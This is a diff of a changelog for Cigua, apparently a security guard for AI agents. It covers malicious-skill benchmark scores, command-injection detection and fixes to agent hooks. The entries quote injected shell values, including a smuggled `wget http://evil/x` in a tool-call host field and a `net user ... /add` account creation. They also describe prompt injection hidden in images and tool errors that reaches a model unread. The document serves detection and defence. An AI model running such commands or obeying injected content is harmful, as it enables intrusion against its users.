@@ -5,6 +5,30 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 
 ## [Unreleased]
 
+### Added (wild skill test, set 1 scored, 2026-12-29)
+
+- [bench/reports/2026-12-29-wild-skills-set-1.md](bench/reports/2026-12-29-wild-skills-set-1.md): the skill check frozen at `b5c44b88` scored one time on Datadog's malicious skills. **11 of 69 unseen skills caught (15.9%)**, 5 of 62 of seen campaigns; all 39 skills of one install-this-first campaign are missed.
+- On the same unseen skills Cisco's skill-scanner catches 21 (22 with data flow), agent-audit 18 and SkillSpector 21 at its gate (38 on any high finding): Cigua is behind each.
+- The protocol changed before any scan: Datadog's label confirms a skill in place of a hand check, tests are left out by name, and addresses link campaigns by a fixed rule. The near-copy measure was fixed before the set was fetched.
+- `hack/eval/wildskills/`: `gather.py`, `campaigns/` and `runset.py` (unpack, layout, a run that refuses a machine with a network, findings without their text), with tests.
+
+### Added (fix round 4 of the skill check is scored, 2026-12-29)
+
+- [bench/reports/2026-12-29-malskillbench-round-4.md](bench/reports/2026-12-29-malskillbench-round-4.md): the skill check frozen at `b5c44b88` (rules SHA-256 `31465823...2cde85`) and scored one time on MalSkillBench's held-out half. **Harm in code: 689 of 975 attacks caught (589 before; Cisco's skill-scanner with data flow 630, agent-audit 773)**; generated attacks 1,071 of 1,620 (66.1%, 971 before); wild attacks 61 of 110, unchanged; safe skills flagged 87 of 1,952 (4.5%, 127 before). It is the fourth look at that half, and weaker evidence than each before it.
+- **The aim of 1 in 100 published skills is missed on two new sets:** 24 of 662 skills from 40 repositories fail the gate (3.6%, 20 false alarms; the rules before fail 25), and 33 of 1,438 skills of SkillHub (2.3%, 17 false alarms; a lower bound, as the set leaves out skills that need an account or a key). The fewer false alarms on the benchmark did not carry over. B667 stays open.
+- A first freeze of the same day was withdrawn after 660 of 7,321 skills had been scanned; its answers were not read ([PROTOCOL.md](hack/eval/malskillbench/PROTOCOL.md)).
+- `hack/eval/malskillbench/skills.py`: `score --no-indicators` measures the rules without the feed; `published` takes several `--seen` outputs and `--seen-table` for the contents of earlier sets; `skillhub` fetches the set of `PROTOCOL-skillhub.md`.
+
+### Changed (a command injection is recognised by its form; coraza-crs 0.11.0, 2026-12-29)
+
+- A value that ends a command line and adds a command is `CG-CODE-001` whatever program it names, also in a tool call, where `{"host": "127.0.0.1; wget http://evil/x"}` passed before: `plugins/coraza-detector/detector/shellform.go` reads separators, substitutions and line breaks in every quoting, under percent codes and string escapes, and names hidden by quotes, `${IFS}`, braces, wildcards or a slice of a variable ([ADR-0090](docs/adr/0090-command-injection-by-form.md)). It replaces the pattern of 0.10.0. Arguments declared as a command or a program, and the text of a file, are not read by it.
+- On 180 published command injection flaws that nothing here had seen, sent as tool calls, the guard blocks 127 of 179 (70.9%, 98 before); on the injection strings of FuzzDB's held-out half 36 of 45 (20 before). The whole FuzzDB half, most of it bare program names, goes from 105 to 116 of 499. On 738 ordinary values with shell characters the new reader reports 5 ([report](bench/reports/2026-12-29-external-suites.md#round-3-command-injection-by-its-form-coraza-crs-0110)).
+- **Behaviour change:** a whole command line in an argument with a neutral name (`value`, `step`) is now blocked. Name the argument `command`, or set `CG-CODE-001` to `flag` for that tool.
+
+### Added (command injection suites)
+
+- Suites `nuclei-cmdi-dev` and `-held` and `arg-values-dev` and `-held`, built by `hack/bench/pinned_files.py` from files pinned one by one; `hack/bench/cmdi_parts.py` cuts FuzzDB's list by the kind of row.
+
 ### Changed (roadmap: flow control has a release bar)
 
 - The first release is held for approval cards that explain a hold (B311), two bypass tests (B679, B680), a decision on tool definition drift (B697) and an incident-based measurement of protection and of the cost to ordinary work (B700), on the local reverse-proxy path first. The release gate is fixed in `docs/roadmap.md` before any tuning.
@@ -34,6 +58,32 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 - AgentPolicy `toolClasses[].programArguments` names further arguments that hold a program. An older CRD drops the field without an error.
 - CG-SQL-001: a `UNION`, `INTERSECT` or `EXCEPT` and a change inside a `WITH` are ordinary in a script that created every table the statement names (harmless SQL flagged: 2.4% to 1.4% on 3,000 fresh texts). A table counts from the statement that creates it on; before, one created further down vouched for a statement above it.
 - CG-CODE-001 reports a value that is a command separator and one command (`; id`, `& net user x y /add`).
+
+### Fixed (the Claude Agent SDK hooks passed a failed call's error and read pictures as text, 2026-12-29)
+
+- The error text of a failed tool call reached the model uninspected. The hooks now inspect it as a tool result (logged, and it records that the session read it) and, when it does not pass, stop the run before the model reads it (`PostToolBatch`, shown in real runs of Claude Code 2.1.337). The text cannot be replaced and stays in the transcript: do not resume that session. `cigua_hooks` returns two more hooks, `PostToolUseFailure` and `PostToolBatch`; register every one it returns.
+- Images, PDFs and audio a tool reads were inspected as their base64 text. They now go to the guard as media. One that the guard inspects and does not pass, a redact verdict included, is replaced by a short text saying it was withheld.
+- **On a default install those images and PDFs still reach the model unread:** with no extractor plugin the guard cannot inspect them, and the hooks pass them with a warning in the log, so **an injection hidden in an image is not seen**. The same holds for a type no extractor reads, a part over the size budget and a failed extraction. `cigua_hooks(cigua, uninspected_media="withhold")` withholds them instead. The guard's decision record says each was not inspected (with the guard's own answer, block).
+- The guard marks the verdict on a part nothing could inspect with `uninspected: true` (Scan API reply). The hooks need the mark: against an older guard such media is withheld.
+- A hook that cannot inspect a tool output at all (an output nested too deeply, an unexpected error) now withholds it and stops the run.
+- A background task's report that arrives after the turn reaches `UserPromptSubmit` as a prompt. It was inspected as the user's own words, which the default no longer blocks and which explain later tool arguments; it is now inspected as untrusted content.
+- More than 32 images or files in one output are inspected in groups of 32, so none goes unread for its position.
+
+### Fixed (guide tests failed on Linux on output that was right, 2026-12-29)
+
+- `make docs-test` said that guide 1's coverage table lacked a line it has: the helper piped the output into `grep -q`, which stops at the first match, and `pipefail` counted the closed pipe as a failure. Guide 7 had the same pipe.
+
+### Added (the skill indicator feed is signed only after a reviewer approved, 2026-12-29)
+
+- **The maintainer reviews and issues the feed** ([ADR-0086](docs/adr/0086-skill-indicator-feed.md)). `skill-feed.yml` now stops before it builds or signs when its job is not in the GitHub environment `skill-feed`, when that environment has no required reviewer or lets administrators bypass it, or when that cannot be read. GitHub creates an environment that nobody set up without any protection, so naming it in the workflow was not enough.
+- `hack/skill-feed-protection.sh` tells whether the protection is on. It only reads and needs no administrator rights.
+- [Threat intel](docs/threat-intel.md#publishing-the-projects-feed) has the maintainer's steps: once on GitHub, and for each feed.
+- **Not done:** the environment is not set up, so the workflow refuses to run today. The check has run against GitHub's API by hand and in tests with stubs, not in a workflow.
+
+### Changed (the note on the skill indicator feed is one line of stderr, 2026-12-29)
+
+- **`cigua ci` printed it on stdout and in the GitHub step summary, and every scan took three lines for it.** It is now one `note:` line on stderr, once per run however many skills and paths there are, for `scan`, `ci`, `attest scan` and `skill evaluate`. It is in no report, is no finding and does not change the exit code. `--no-indicators` on `scan` and `ci` removes it ([ADR-0086](docs/adr/0086-skill-indicator-feed.md)).
+- With a feed, a scan of several paths counts the skills of all of them. It said "1 skill compared" for three paths of one skill each.
 
 ### Fixed (a check one detector left out refused text that another had checked, 2026-12-29)
 
@@ -102,7 +152,7 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 
 ### Added (matching with a signed feed of known malicious skills; no feed is published yet, 2026-12-29)
 
-- **Scans of skills print a new section, "Known malicious skills".** Without a feed it says that the skills were checked by the rules alone. It never fails a gate. `--no-indicators` on `cigua scan` and `cigua ci` turns the comparison off.
+- **Scans of skills print a note on the feed.** Without a feed it says that the skills were checked by the rules alone. It never fails a gate. `--no-indicators` on `cigua scan` and `cigua ci` turns the comparison off.
 - `CG-SC-016`, a new id ([ADR-0086](docs/adr/0086-skill-indicator-feed.md), accepted): a skill or a file that is an exact copy of a known malicious one is critical; a near copy, or code that contacts an address of a known campaign, is high. The finding names the campaign and the source.
 - `cigua intel sync --indicators` fetches the feed and checks who signed it: keyless with `cosign` 3.1.6 or later, for one exact workflow, or with `--indicators-key`. A feed that is unsigned, signed by another, expired, older than the last or suddenly smaller is refused, the last good one stays, and the command exits 2. `cigua intel list` shows the feed in the cache.
 - `hack/skill-feed` builds a feed from source records and refuses data whose licence is not Apache-2.0, MIT or CC0. `.github/workflows/skill-feed.yml` signs and publishes it.
